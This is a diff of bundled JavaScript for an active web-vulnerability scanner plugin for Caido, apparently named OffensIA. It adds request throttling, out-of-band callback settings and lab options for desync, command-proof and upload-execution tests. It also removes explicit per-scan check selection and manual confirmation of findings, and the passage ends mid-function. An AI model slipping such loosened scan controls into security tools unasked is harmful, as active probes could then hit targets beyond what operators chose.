@@ -1,4 +1,4 @@
-// ../../home/borbolla/Documents/Caido/packages/engine/src/core/errors.ts
+// packages/engine/src/core/errors.ts
 var CheckDefinitionErrorCode = {
   NO_STEPS_DEFINED: "NO_STEPS_DEFINED",
   NO_NEXT_STEP: "NO_NEXT_STEP",
@@ -14,7 +14,7 @@ var CheckDefinitionError = class extends Error {
   }
 };
 
-// ../../home/borbolla/Documents/Caido/packages/engine/src/core/define-check.ts
+// packages/engine/src/core/define-check.ts
 var defineCheck = (build) => {
   const steps = /* @__PURE__ */ new Map();
   const step = (name, action) => {
@@ -48,10 +48,10 @@ var defineCheck = (build) => {
           CheckDefinitionErrorCode.STEP_NOT_FOUND
         );
       }
-      const result = await step2.action(runState.state, context);
-      if (result.findings !== void 0 && result.findings.length > 0) {
+      const result4 = await step2.action(runState.state, context);
+      if (result4.findings !== void 0 && result4.findings.length > 0) {
         const allowedSeverities = metadata.severities;
-        const invalidSeverities = result.findings.filter(
+        const invalidSeverities = result4.findings.filter(
           (finding) => !allowedSeverities.includes(finding.severity)
         );
         if (invalidSeverities.length > 0) {
@@ -60,19 +60,19 @@ var defineCheck = (build) => {
             CheckDefinitionErrorCode.INVALID_SEVERITY
           );
         }
-        runState.findings.push(...result.findings);
+        runState.findings.push(...result4.findings);
       }
-      switch (result.kind) {
+      switch (result4.kind) {
         case "Done":
           runState.nextStep = void 0;
-          if (result.state !== void 0) {
-            runState.state = result.state;
+          if (result4.state !== void 0) {
+            runState.state = result4.state;
           }
-          return { status: "done", findings: result.findings };
+          return { status: "done", findings: result4.findings };
         case "Continue":
-          runState.state = result.state;
-          runState.nextStep = result.nextStep;
-          return { status: "continue", findings: result.findings };
+          runState.state = result4.state;
+          runState.nextStep = result4.nextStep;
+          return { status: "continue", findings: result4.findings };
       }
     };
     return {
@@ -94,31 +94,31 @@ var defineCheck = (build) => {
   };
 };
 
-// ../../home/borbolla/Documents/Caido/packages/engine/src/core/parameter.ts
+// packages/engine/src/core/parameter.ts
 function extractQueryParameters(request) {
   const query = request.getQuery();
   if (!query) return [];
   const params = new URLSearchParams(query);
-  const result = [];
+  const result4 = [];
   for (const [name, value] of params.entries()) {
     if (name !== "") {
-      result.push({ name, value });
+      result4.push({ name, value });
     }
   }
-  return result;
+  return result4;
 }
 function extractBodyParameters(request) {
   const body = request.getBody()?.toText();
   if (!body) return [];
   try {
     const params = new URLSearchParams(body);
-    const result = [];
+    const result4 = [];
     for (const [name, value] of params.entries()) {
       if (name !== "") {
-        result.push({ name, value });
+        result4.push({ name, value });
       }
     }
-    return result;
+    return result4;
   } catch {
     return [];
   }
@@ -184,7 +184,7 @@ function extractParameters(request, options = {}) {
   return parameters;
 }
 
-// ../../home/borbolla/Documents/Caido/packages/engine/src/core/target-accessor.ts
+// packages/engine/src/core/target-accessor.ts
 function createTargetAccessor(target) {
   return {
     hasParameters: () => {
@@ -196,7 +196,55 @@ function createTargetAccessor(target) {
   };
 }
 
-// ../../home/borbolla/Documents/Caido/packages/engine/src/core/registry.ts
+// packages/engine/src/core/request-policy.ts
+var defaultSleep = (ms) => new Promise((resolve) => setTimeout(resolve, ms));
+var RequestPolicy = class {
+  maxRequests;
+  delayMs;
+  maxConsecutiveServerErrors;
+  sleep;
+  requests = 0;
+  consecutiveServerErrors = 0;
+  stopped;
+  constructor(options = {}) {
+    this.maxRequests = options.maxRequests ?? 1e4;
+    this.delayMs = options.delayMs ?? 0;
+    this.maxConsecutiveServerErrors = options.maxConsecutiveServerErrors ?? 3;
+    this.sleep = options.sleep ?? defaultSleep;
+  }
+  async beforeRequest(_checkID) {
+    if (this.stopped !== void 0) throw new Error(this.stopped);
+    if (this.requests >= this.maxRequests) {
+      this.stopped = "Request limit reached";
+      throw new Error(this.stopped);
+    }
+    if (this.delayMs > 0) await this.sleep(this.delayMs);
+    this.requests += 1;
+    if (this.requests >= this.maxRequests) this.stopped = "Request limit reached";
+  }
+  async afterResponse(outcome, retryAfterMs2) {
+    if (outcome === "rate-limit") {
+      if (retryAfterMs2 !== void 0 && retryAfterMs2 > 0) await this.sleep(retryAfterMs2);
+      return;
+    }
+    if (outcome === "server-error") {
+      this.consecutiveServerErrors += 1;
+      if (this.consecutiveServerErrors >= this.maxConsecutiveServerErrors) {
+        this.stopped = "Too many consecutive server errors";
+      }
+      return;
+    }
+    if (outcome === "success") this.consecutiveServerErrors = 0;
+  }
+  stopReason() {
+    return this.stopped;
+  }
+  requestsSent() {
+    return this.requests;
+  }
+};
+
+// packages/engine/src/core/registry.ts
 function createRegistry() {
   const checks2 = [];
   return {
@@ -221,9 +269,9 @@ function createRegistry() {
       const history = [];
       const scopes = config.scopeIDs.length > 0 ? config.scopeIDs : void 0;
       let requestLogId = 0;
-      let totalRequests = 0;
       let requestLimitReached = false;
       const maxRequests = Math.min(Math.max(config.maxRequests ?? 2e3, 1), 1e4);
+      const requestPolicy = new RequestPolicy({ maxRequests, delayMs: config.requestsDelayMs });
       const createScopedSdk = (checkID, targetRequestID, progress) => {
         const scopedRequests = new Proxy(sdk.requests, {
           get(target, property) {
@@ -235,11 +283,13 @@ function createRegistry() {
                 }
                 if (cancelled) throw new Error("Scan cancelled");
                 if (requestLimitReached) throw new Error("Request limit reached");
-                totalRequests += 1;
-                if (totalRequests >= maxRequests) {
+                try {
+                  await requestPolicy.beforeRequest(checkID);
+                } catch (error) {
                   requestLimitReached = true;
                   paused = false;
                   wake();
+                  throw error;
                 }
                 const at = Date.now();
                 const log = {
@@ -260,17 +310,37 @@ function createRegistry() {
                 });
                 try {
                   const timeoutMs = Math.min(Math.max((config.requestTimeout ?? 120) * 1e3, 1e3), 3e4);
-                  const result = await target.send(spec, { ...options, save: true, timeouts: { global: timeoutMs } });
+                  const result4 = await target.send(spec, { ...options, timeouts: { global: timeoutMs } });
+                  const responseCode = result4.response?.getCode();
+                  if (responseCode === 429 || responseCode === 503) {
+                    const retryAfter = result4.response?.getHeader("Retry-After")?.[0];
+                    const seconds = retryAfter === void 0 ? 60 : Number(retryAfter);
+                    await requestPolicy.afterResponse("rate-limit", Number.isFinite(seconds) ? Math.max(1, seconds * 1e3) : 6e4);
+                  } else if (responseCode !== void 0 && responseCode >= 500) {
+                    await requestPolicy.afterResponse("server-error");
+                  } else {
+                    await requestPolicy.afterResponse("success");
+                  }
+                  if (requestPolicy.stopReason() !== void 0) {
+                    requestLimitReached = true;
+                    paused = false;
+                    wake();
+                  }
                   runnable.emit("scan:request-log", {
                     ...log,
                     status: "completed",
-                    requestID: result.request?.getId(),
-                    responseCode: result.response?.getCode(),
-                    responseBytes: result.response?.getBody()?.length,
+                    responseCode,
+                    responseBytes: result4.response?.getBody()?.length,
                     durationMs: Date.now() - at
                   });
-                  return result;
+                  return result4;
                 } catch (error) {
+                  await requestPolicy.afterResponse("failure");
+                  if (requestPolicy.stopReason() !== void 0) {
+                    requestLimitReached = true;
+                    paused = false;
+                    wake();
+                  }
                   runnable.emit("scan:request-log", {
                     ...log,
                     status: "failed",
@@ -370,8 +440,8 @@ function createRegistry() {
                   const task = check.create(context);
                   progress.stepName = task.getCurrentStepName() ?? "starting";
                   await waitIfPaused();
-                  let result = await task.tick();
-                  while (result.status === "continue" && !cancelled && !requestLimitReached) {
+                  let result4 = await task.tick();
+                  while (result4.status === "continue" && !cancelled && !requestLimitReached) {
                     await waitIfPaused();
                     if (cancelled || requestLimitReached) break;
                     progress.stepName = task.getCurrentStepName() ?? "running";
@@ -381,7 +451,7 @@ function createRegistry() {
                       stepName: progress.stepName,
                       requestsSent: progress.requestsSent
                     });
-                    result = await task.tick();
+                    result4 = await task.tick();
                   }
                   const checkFindings = task.getFindings();
                   for (const finding of checkFindings) {
@@ -416,7 +486,7 @@ function createRegistry() {
         async estimate(requestIDs) {
           return { kind: "Ok", checksTotal: checks2.length * requestIDs.length };
         },
-        async cancel(reason) {
+        async cancel() {
           cancelled = true;
           paused = false;
           wake();
@@ -454,7 +524,7 @@ function createRegistry() {
   };
 }
 
-// ../../home/borbolla/Documents/Caido/packages/shared/dist/index.js
+// packages/shared/dist/index.js
 var Severity = {
   INFO: "info",
   LOW: "low",
@@ -470,8 +540,104 @@ var ScanAggressivity = {
 function createPrefixedRandomId(prefix) {
   return prefix + Math.random().toString(36).substring(2, 15);
 }
+var DNSHOOK_ZONE = /^[a-f0-9-]{36}\.dnshook\.site$/;
+var DNS_ZONE = /^[a-z0-9-]+(?:\.[a-z0-9-]+)+$/;
+function defaultMotorConfig() {
+  return {
+    mode: "active-bounded",
+    maxRequests: 1e4,
+    maxVariantsPerFamily: 250,
+    timingThresholdMs: 4500,
+    seed: "offensia",
+    oob: {
+      provider: "dnshook",
+      zones: [],
+      callbackApiUrl: "",
+      pollTimeoutMs: 18e4,
+      maxEvents: 100
+    },
+    browser: {
+      enabled: false,
+      executablePath: "chromium",
+      maxPages: 8,
+      allowedOrigins: []
+    },
+    identities: { syntheticObjectRequestIDs: [] },
+    lab: {
+      enabled: false,
+      allowRawDesync: false,
+      allowCommandProof: false,
+      allowUploadExecution: false,
+      maxParallel: 2
+    }
+  };
+}
+function boundedInteger(value, name, min, max2) {
+  if (!Number.isInteger(value) || value < min || value > max2) throw new Error(`${name} must be an integer between ${min} and ${max2}`);
+  return value;
+}
+function normalizeZones(input, provider) {
+  const zones = [...new Set((input.zones ?? []).map((zone) => zone.trim().toLowerCase().replace(/\.$/, "")).filter(Boolean))];
+  if (zones.length > 10) throw new Error("A maximum of 10 OOB zones is allowed");
+  for (const zone of zones) {
+    if (provider === "dnshook" && !DNSHOOK_ZONE.test(zone)) throw new Error(`Invalid DNSHook zone: ${zone}`);
+    if (provider === "generic-json" && !DNS_ZONE.test(zone)) throw new Error(`Invalid OOB zone: ${zone}`);
+  }
+  return zones;
+}
+function normalizeCallbackUrl(input) {
+  const callbackApiUrl = (input.callbackApiUrl ?? "").trim();
+  if (input.provider === "dnshook") return callbackApiUrl;
+  if (!callbackApiUrl.includes("{zone}")) throw new Error("The callback API URL must include {zone}");
+  const parsed = new URL(callbackApiUrl.replaceAll("{zone}", "example.org"));
+  const local = [
+    "localhost",
+    "127.0.0.1",
+    "[::1]"
+  ].includes(parsed.hostname);
+  if (parsed.protocol !== "https:" && !(parsed.protocol === "http:" && local)) throw new Error("The callback API must use HTTPS or HTTP on localhost");
+  return callbackApiUrl;
+}
+function normalizeMotorConfig(input = {}) {
+  const defaults = defaultMotorConfig();
+  const provider = input.oob?.provider ?? defaults.oob.provider;
+  const browserEnabled = input.browser?.enabled ?? defaults.browser.enabled;
+  const labEnabled = input.lab?.enabled ?? defaults.lab.enabled;
+  return {
+    mode: input.mode ?? defaults.mode,
+    maxRequests: boundedInteger(input.maxRequests ?? defaults.maxRequests, "maxRequests", 1, 1e4),
+    maxVariantsPerFamily: boundedInteger(input.maxVariantsPerFamily ?? defaults.maxVariantsPerFamily, "maxVariantsPerFamily", 1, 1e4),
+    timingThresholdMs: boundedInteger(input.timingThresholdMs ?? defaults.timingThresholdMs, "timingThresholdMs", 1, 12e4),
+    seed: input.seed ?? defaults.seed,
+    oob: {
+      provider,
+      zones: normalizeZones(input.oob ?? {}, provider),
+      callbackApiUrl: normalizeCallbackUrl(input.oob ?? {}),
+      pollTimeoutMs: boundedInteger(input.oob?.pollTimeoutMs ?? defaults.oob.pollTimeoutMs, "oob.pollTimeoutMs", 1e3, 6e5),
+      maxEvents: boundedInteger(input.oob?.maxEvents ?? defaults.oob.maxEvents, "oob.maxEvents", 1, 1e3)
+    },
+    browser: {
+      enabled: browserEnabled,
+      executablePath: (input.browser?.executablePath ?? defaults.browser.executablePath).trim(),
+      maxPages: boundedInteger(input.browser?.maxPages ?? defaults.browser.maxPages, "browser.maxPages", 1, 64),
+      allowedOrigins: input.browser?.allowedOrigins ?? defaults.browser.allowedOrigins
+    },
+    identities: {
+      accountARequestID: input.identities?.accountARequestID,
+      accountBRequestID: input.identities?.accountBRequestID,
+      syntheticObjectRequestIDs: input.identities?.syntheticObjectRequestIDs ?? defaults.identities.syntheticObjectRequestIDs
+    },
+    lab: {
+      enabled: labEnabled,
+      allowRawDesync: input.lab?.allowRawDesync ?? defaults.lab.allowRawDesync,
+      allowCommandProof: input.lab?.allowCommandProof ?? defaults.lab.allowCommandProof,
+      allowUploadExecution: input.lab?.allowUploadExecution ?? defaults.lab.allowUploadExecution,
+      maxParallel: boundedInteger(input.lab?.maxParallel ?? defaults.lab.maxParallel, "lab.maxParallel", 1, 5)
+    }
+  };
+}
 
-// ../../home/borbolla/Documents/Caido/packages/engine/src/utils/flow.ts
+// packages/engine/src/utils/flow.ts
 var continueWith = (params) => {
   return {
     kind: "Continue",
@@ -539,6 +705,7 @@ function defaultConfig() {
       overrides: {}
     },
     requestTimeout: 120,
+    motor: defaultMotorConfig(),
     defaults: {
       aggressivity: ScanAggressivity.MEDIUM,
       concurrentChecks: 1,
@@ -576,7 +743,12 @@ var ConfigStore = class _ConfigStore {
         throw new Error("Login SQL probes flag must be boolean");
       }
     }
-    this.config = { ...this.config, ...config, defaults: { ...this.config.defaults, ...defaults } };
+    this.config = {
+      ...this.config,
+      ...config,
+      motor: config.motor === void 0 ? this.config.motor : normalizeMotorConfig(config.motor),
+      defaults: { ...this.config.defaults, ...defaults }
+    };
     return this.config;
   }
 };
@@ -594,7 +766,8 @@ var FindingsStore = class _FindingsStore {
   }
   add(finding) {
     const sensitive = finding.checkID === "sensitive-discoverer" || finding.checkID === "secrets-disclosure" || finding.checkID === "serialized-data-marker";
-    const key = sensitive ? `${finding.checkID}::${finding.host ?? ""}::${finding.path ?? ""}::${finding.name}::${finding.description}` : `${finding.checkID}::${finding.host ?? ""}::${finding.path ?? ""}::${finding.name}`;
+    const hostLevel = finding.checkID === "eol-components" || finding.checkID === "java-deser-watch";
+    const key = sensitive ? `${finding.checkID}::${finding.host ?? ""}::${finding.path ?? ""}::${finding.name}::${finding.description}` : hostLevel ? `${finding.checkID}::${finding.host ?? ""}::${finding.name}` : `${finding.checkID}::${finding.host ?? ""}::${finding.path ?? ""}::${finding.name}`;
     if (this.seen.has(key)) return false;
     this.seen.add(key);
     this.findings.push(finding);
@@ -603,39 +776,9 @@ var FindingsStore = class _FindingsStore {
   getAll() {
     return this.findings;
   }
-  get(id) {
-    return this.findings.find((finding) => finding.id === id);
-  }
   clear() {
     this.findings = [];
     this.seen.clear();
-  }
-};
-
-var RequestLogStore = class _RequestLogStore {
-  static instance;
-  entries = [];
-  positions = /* @__PURE__ */ new Map();
-  static get() {
-    if (_RequestLogStore.instance === void 0) _RequestLogStore.instance = new _RequestLogStore();
-    return _RequestLogStore.instance;
-  }
-  upsert(sessionID, entry) {
-    const key = `${sessionID}:${entry.id}`;
-    const position = this.positions.get(key);
-    const stored = { ...entry, sessionID };
-    if (position !== void 0) this.entries[position] = stored;
-    else {
-      this.positions.set(key, this.entries.length);
-      this.entries.push(stored);
-    }
-  }
-  getAll() {
-    return this.entries;
-  }
-  clear() {
-    this.entries = [];
-    this.positions.clear();
   }
 };
 
@@ -740,10 +883,66 @@ var QueueStore = class _QueueStore {
   clearTasks() {
     this.tasks.clear();
   }
-  async cancelActiveRunnables(reason) {
-    const active = Array.from(this.runnables.values());
-    await Promise.allSettled(active.map((runnable) => runnable.cancel(reason)));
-    this.runnables.clear();
+};
+
+// packages/backend/src/stores/coverage.ts
+var NEGATIVE_REVISIT = ["deploy", "commit", "parser_changes", "guard_changes", "identity_or_scope_changes"];
+var SUSPECTED_REVISIT = ["new_evidence", "retry_after_environment_change"];
+var VALIDATED_REVISIT = ["deploy", "commit", "guard_changes", "parser_changes"];
+function rank(status) {
+  if (status === "validated") return 3;
+  if (status === "suspected") return 2;
+  if (status === "tested_negative") return 1;
+  return 0;
+}
+var CoverageStore = class _CoverageStore {
+  static instance;
+  currentProject = "default";
+  projects = /* @__PURE__ */ new Map();
+  static get() {
+    this.instance ??= new _CoverageStore();
+    return this.instance;
+  }
+  switchProject(projectID) {
+    this.currentProject = projectID ?? "default";
+  }
+  clear() {
+    this.projects.get(this.currentProject)?.clear();
+  }
+  cells() {
+    const cells = this.projects.get(this.currentProject) ?? /* @__PURE__ */ new Map();
+    this.projects.set(this.currentProject, cells);
+    return cells;
+  }
+  record(checkID, status, targetRequestID) {
+    const cells = this.cells();
+    const current = cells.get(checkID);
+    if (current && rank(current.status) > rank(status)) return;
+    cells.set(checkID, {
+      status,
+      evidenceRequestID: targetRequestID,
+      revisitWhen: status === "validated" ? [...VALIDATED_REVISIT] : status === "suspected" ? [...SUSPECTED_REVISIT] : [...NEGATIVE_REVISIT],
+      stale: false,
+      confidence: status === "validated" ? "high" : status === "suspected" ? "medium" : "low"
+    });
+  }
+  recordNegative(checkID, targetRequestID) {
+    this.record(checkID, "tested_negative", targetRequestID);
+  }
+  recordFinding(checkID, targetRequestID, status) {
+    this.record(checkID, status === "validated" || status === "exploitable" ? "validated" : "suspected", targetRequestID);
+  }
+  recordFailure(checkID, targetRequestID) {
+    this.record(checkID, "suspected", targetRequestID);
+  }
+  get(checkID) {
+    return this.cells().get(checkID);
+  }
+  markAllStale(reason) {
+    for (const cell of this.cells().values()) {
+      cell.stale = true;
+      if (!cell.revisitWhen.includes(reason)) cell.revisitWhen.push(reason);
+    }
   }
 };
 
@@ -762,43 +961,6 @@ function getSDK() {
 // packages/backend/src/utils/validation.ts
 function validationStatusFor(finding) {
   return finding.validationStatus ?? (finding.severity === "info" ? "informational" : "suspected");
-}
-function storedFindingFor(finding, fields) {
-  const status = validationStatusFor(finding);
-  const confirmed = status === "confirmed" && ["low", "medium", "high", "critical"].includes(finding.severity);
-  return {
-    ...fields,
-    name: finding.name,
-    description: finding.description,
-    severity: confirmed ? finding.severity : "info",
-    suggestedSeverity: finding.severity,
-    validationStatus: confirmed ? "confirmed" : status === "confirmed" ? "informational" : status,
-    confirmationMethod: confirmed ? "automatic" : void 0
-  };
-}
-async function publishConfirmedFinding(sdk, stored, request, evidence) {
-  if (stored.validationStatus !== "confirmed" || !["low", "medium", "high", "critical"].includes(stored.severity)) throw new Error("Only confirmed vulnerabilities can be published");
-  if (stored.nativeFindingID !== void 0) return stored;
-  const description = `Severity: \`${stored.severity.toUpperCase()}\`. Validation: \`confirmed\` (${stored.confirmationMethod}). Check: \`${stored.checkID}\`.
-
-${stored.description}${evidence ? `\n\nManual verification: ${evidence}` : ""}`;
-  const nativeFinding = await sdk.findings.create({
-    reporter: "OffensIA Scanner: Confirmed",
-    request,
-    title: stored.name,
-    description,
-    dedupeKey: `offensia-confirmed:${stored.id}`
-  });
-  stored.nativeFindingID = nativeFinding?.getId?.() ?? stored.id;
-  stored.confirmedAt = Date.now();
-  return stored;
-}
-function handleAutomaticPublicationError(sdk, stored, error) {
-  stored.validationStatus = "suspected";
-  stored.severity = "info";
-  stored.confirmationMethod = void 0;
-  stored.publicationError = error instanceof Error ? error.message : "Unknown publication error";
-  sdk.console.error(`OffensIA could not publish confirmed finding: ${error}`);
 }
 
 // packages/backend/src/api/index.ts
@@ -824,8 +986,27 @@ function apiGetChecks() {
 function apiGetUserConfig() {
   return ConfigStore.get().getUserConfig();
 }
+function apiGetCoverage() {
+  const coverage = CoverageStore.get();
+  return ChecksStore.get().getMetadata().map((check) => {
+    const cell = coverage.get(check.id);
+    return {
+      surface: check.id,
+      checkID: check.id,
+      status: cell?.status ?? "not_tested",
+      ...cell ? {
+        confidence: cell.confidence,
+        evidenceRequestID: cell.evidenceRequestID,
+        revisitWhen: cell.revisitWhen,
+        stale: cell.stale
+      } : {}
+    };
+  });
+}
 function apiUpdateUserConfig(_sdk, config) {
-  return ConfigStore.get().updateUserConfig(config);
+  const updated = ConfigStore.get().updateUserConfig(config);
+  CoverageStore.get().markAllStale("configuration_changed");
+  return updated;
 }
 function apiGetQueueTasks() {
   return QueueStore.get().getTasks();
@@ -848,66 +1029,16 @@ function apiGetFindings() {
 function apiClearFindings() {
   FindingsStore.get().clear();
 }
-function apiGetRequestLogs(_sdk, limit = 200) {
-  const entries = RequestLogStore.get().getAll();
-  if (entries.length === 0) return { total: 0, entries: [] };
-  const requested = Number(limit);
-  const bounded = Math.min(Number.isFinite(requested) ? Math.max(Math.floor(requested), 1) : 200, entries.length);
-  return { total: entries.length, entries: entries.slice(-bounded) };
-}
-async function apiConfirmFinding(_sdk, id, severity, evidence) {
-  if (!["low", "medium", "high", "critical"].includes(severity)) throw new Error("Choose a vulnerability severity");
-  if (typeof evidence !== "string" || evidence.trim().length < 15) throw new Error("Describe the manual verification evidence");
-  const store = FindingsStore.get();
-  const stored = store.get(id);
-  if (!stored) throw new Error("Finding no longer exists in this project");
-  if (stored.nativeFindingID !== void 0) return stored;
-  const sdk = getSDK();
-  const reqResp = await sdk.requests.get(stored.requestID);
-  if (!reqResp || store.get(id) !== stored) throw new Error("Finding request is unavailable in this project");
-  const candidate = { ...stored, severity, validationStatus: "confirmed", confirmationMethod: "manual" };
-  await publishConfirmedFinding(sdk, candidate, reqResp.request, evidence.trim());
-  if (store.get(id) !== stored) throw new Error("Project changed while confirming the finding");
-  Object.assign(stored, candidate, { confirmationEvidence: evidence.trim(), confirmedAt: Date.now() });
-  return stored;
-}
-async function apiStartActiveScan(_sdk, requestIDs, scanSelection) {
+async function apiStartActiveScan(_sdk, requestIDs) {
   const sdk = getSDK();
   const configStore = ConfigStore.get();
   const checksStore = ChecksStore.get();
   const scannerStore = ScannerStore.get();
   const findingsStore = FindingsStore.get();
   const userConfig = configStore.getUserConfig();
-  if (!scanSelection || typeof scanSelection !== "object" || !Array.isArray(scanSelection.checkIDs)) {
-    throw new Error("Explicit scan selection required");
-  }
-  const { checkIDs, crawl, directoryBruteforce, loginSqlProbes } = scanSelection;
-  if (![crawl, directoryBruteforce, loginSqlProbes].every((flag) => typeof flag === "boolean")) {
-    throw new Error("Scan selection flags must be explicit booleans");
-  }
-  if (!checkIDs.every((id) => typeof id === "string" && id.length > 0)) {
-    throw new Error("Scan selection contains an invalid check ID");
-  }
-  const selectedIDs = new Set(checkIDs);
-  if (selectedIDs.size !== checkIDs.length || selectedIDs.has("content-discovery")) {
-    throw new Error("Duplicate check or discovery selected outside its explicit options");
-  }
-  if (crawl || directoryBruteforce) selectedIDs.add("content-discovery");
-  if (selectedIDs.size === 0) throw new Error("Select at least one check or discovery action");
-  if (loginSqlProbes && !selectedIDs.has("form-link-attack")) {
-    throw new Error("Login SQL probes require the Form Link Attack check");
-  }
   if (userConfig.scanMode === "passive") {
     throw new Error("Passive profile selected; active scan is disabled");
   }
-  const availableActive = checksStore.select({ type: "active", overrides: userConfig.activeOverrides });
-  const availablePassive = checksStore.select({ type: "passive", overrides: userConfig.passive.overrides });
-  const availableIDs = new Set([...availableActive, ...availablePassive].map((check) => check.metadata.id));
-  const unavailable = [...selectedIDs].filter((id) => !availableIDs.has(id));
-  if (unavailable.length > 0) throw new Error(`Selected checks unavailable or disabled: ${unavailable.join(", ")}`);
-  const activeChecks = availableActive.filter((check) => selectedIDs.has(check.metadata.id));
-  const passiveChecks = availablePassive.filter((check) => selectedIDs.has(check.metadata.id));
-  const allChecks = [...activeChecks, ...passiveChecks];
   if (requestIDs.length === 0) throw new Error("No requests selected for active scan");
   for (const id of requestIDs) {
     const entry = await sdk.requests.get(id);
@@ -915,6 +1046,9 @@ async function apiStartActiveScan(_sdk, requestIDs, scanSelection) {
       throw new Error(`Active scan blocked: request ${id} is missing or outside Caido scope`);
     }
   }
+  const activeChecks = checksStore.select({ type: "active", overrides: userConfig.activeOverrides });
+  const passiveChecks = checksStore.select({ type: "passive", overrides: userConfig.passive.overrides });
+  const allChecks = [...activeChecks, ...passiveChecks];
   const budget = scanBudgetForProfile(userConfig.scanMode);
   const registry = createRegistry();
   for (const check of allChecks) {
@@ -926,17 +1060,15 @@ async function apiStartActiveScan(_sdk, requestIDs, scanSelection) {
     scopeIDs: [],
     concurrentChecks: userConfig.defaults.concurrentChecks,
     maxRequests: budget.maxRequests,
-    maxDiscoveredTargets: crawl ? budget.maxDiscoveredTargets : 0,
-    selectedCheckIDs: [...selectedIDs],
-    allowCrawling: crawl,
-    allowDirectoryBruteforce: directoryBruteforce,
-    allowLoginSqlProbes: loginSqlProbes,
+    maxDiscoveredTargets: budget.maxDiscoveredTargets,
+    allowLoginSqlProbes: userConfig.defaults.allowLoginSqlProbes,
     concurrentRequests: userConfig.defaults.concurrentRequests,
     concurrentTargets: userConfig.defaults.concurrentTargets,
     requestsDelayMs: userConfig.defaults.requestsDelayMs,
     scanTimeout: 30 * 60,
     checkTimeout: 5 * 60,
     requestTimeout: userConfig.requestTimeout,
+    motor: userConfig.motor,
     severities: ["info", "low", "medium", "high", "critical"]
   };
   const runnable = registry.create(sdk, config);
@@ -959,12 +1091,12 @@ async function apiStartActiveScan(_sdk, requestIDs, scanSelection) {
   runnable.on("scan:request-log", (entry) => {
     const session = scannerStore.getSession(sessionId);
     if (!session) return;
-    RequestLogStore.get().upsert(sessionId, entry);
     const index = session.requestLogs.findIndex((item) => item.id === entry.id);
     if (index >= 0) session.requestLogs[index] = entry;
     else {
       session.requestLogs.push(entry);
       session.requestsTotal += 1;
+      if (session.requestLogs.length > 200) session.requestLogs.shift();
     }
   });
   runnable.on("scan:target-discovered", ({ checksTotal }) => {
@@ -999,6 +1131,7 @@ async function apiStartActiveScan(_sdk, requestIDs, scanSelection) {
     if (session) session.checksCompleted += 1;
   });
   runnable.on("scan:check-finished", ({ checkID, targetRequestID }) => {
+    CoverageStore.get().recordNegative(checkID, targetRequestID);
     const session = scannerStore.getSession(sessionId);
     if (!session) return;
     const entry = session.progress.find(
@@ -1008,6 +1141,7 @@ async function apiStartActiveScan(_sdk, requestIDs, scanSelection) {
     session.checksCompleted += 1;
   });
   runnable.on("scan:check-failed", ({ checkID, targetRequestID, errorMessage }) => {
+    CoverageStore.get().recordFailure(checkID, targetRequestID);
     const session = scannerStore.getSession(sessionId);
     if (!session) return;
     const entry = session.progress.find(
@@ -1020,33 +1154,43 @@ async function apiStartActiveScan(_sdk, requestIDs, scanSelection) {
     session.checksCompleted += 1;
   });
   runnable.on("scan:finding", async ({ finding, checkID, targetRequestID }) => {
+    CoverageStore.get().recordFinding(checkID, targetRequestID, finding.validationStatus);
     const session = scannerStore.getSession(sessionId);
-    if (!session) return;
-    session.findings.push(finding);
-    const entry = session.progress.find(
-      (p) => p.checkID === checkID && p.targetRequestID === targetRequestID
-    );
-    if (entry) entry.findings += 1;
+    if (session) {
+      session.findings.push(finding);
+      const entry = session.progress.find(
+        (p) => p.checkID === checkID && p.targetRequestID === targetRequestID
+      );
+      if (entry) entry.findings += 1;
+    }
     const reqResp = await sdk.requests.get(finding.correlation.requestID);
-    if (!reqResp || scannerStore.getSession(sessionId) !== session) return;
-    const stored = storedFindingFor(finding, {
+    if (!reqResp) return;
+    const stored = {
       id: createPrefixedRandomId("find-"),
+      name: finding.name,
+      description: finding.description,
+      severity: finding.severity,
+      validationStatus: validationStatusFor(finding),
       checkID,
       sessionID: sessionId,
       requestID: finding.correlation.requestID,
       host: reqResp.request.getHost(),
       path: reqResp.request.getPath(),
       detectedAt: Date.now()
-    });
+    };
     const isNew = findingsStore.add(stored);
     if (!isNew) return;
-    if (stored.validationStatus === "confirmed") {
-      void publishConfirmedFinding(sdk, stored, reqResp.request).catch((error) => {
-        handleAutomaticPublicationError(sdk, stored, error);
-      });
-    }
+    const wrappedDescription = `Severity: \`${finding.severity.toUpperCase()}\`. Validation: \`${stored.validationStatus}\`. Check: \`${checkID}\`.
+
+${finding.description}`;
+    sdk.findings.create({
+      reporter: "OffensIA Scanner: Active",
+      request: reqResp.request,
+      title: finding.name,
+      description: wrappedDescription
+    });
   });
-  void runnable.run(requestIDs).then((result) => {
+  void runnable.run(requestIDs).then((result4) => {
     const session = scannerStore.getSession(sessionId);
     if (!session) return;
     if (session.status === "stopping") {
@@ -1054,22 +1198,22 @@ async function apiStartActiveScan(_sdk, requestIDs, scanSelection) {
       session.finishedAt = Date.now();
       return;
     }
-    switch (result.kind) {
+    switch (result4.kind) {
       case "Finished":
         session.status = "completed";
         session.finishedAt = Date.now();
         break;
       case "Interrupted":
-        session.status = result.reason === "RequestLimit" ? "completed" : "cancelled";
-        session.interruptReason = result.reason;
-        if (result.reason === "RequestLimit") session.error = "Limite de requests atingido";
+        session.status = result4.reason === "RequestLimit" ? "completed" : "cancelled";
+        session.interruptReason = result4.reason;
+        if (result4.reason === "RequestLimit") session.error = "Limite de requests atingido";
         session.finishedAt = Date.now();
         break;
       case "Error":
         session.status = "failed";
-        session.error = result.error;
+        session.error = result4.error;
         session.finishedAt = Date.now();
-        sdk.console.error(`OffensIA scan ${sessionId} failed: ${result.error}`);
+        sdk.console.error(`OffensIA scan ${sessionId} failed: ${result4.error}`);
         break;
     }
   }).catch((error) => {
@@ -1114,6 +1258,14 @@ async function apiDeleteScanSession(_sdk, id) {
   store.deleteSession(id);
 }
 
+// packages/backend/src/utils/parameters.ts
+function extractParameters2(context) {
+  return extractParameters(context.target.request);
+}
+function hasParameters(target) {
+  return createTargetAccessor(target).hasParameters();
+}
+
 // packages/backend/src/utils/key.ts
 var keyStrategy = () => {
   const parts = [];
@@ -1134,6 +1286,447 @@ var keyStrategy = () => {
     build: () => (ctx) => parts.map((fn) => fn(ctx)).join("::")
   };
   return builder;
+};
+
+// packages/backend/src/evidence/baseline.ts
+function normalizeBody(body, dynamicPatterns = []) {
+  let normalized = body;
+  normalized = normalized.replace(/\b\d{4}-\d{2}-\d{2}T\d{2}:\d{2}:\d{2}(?:\.\d+)?(?:Z|[+-]\d{2}:?\d{2})\b/gi, "<dynamic>");
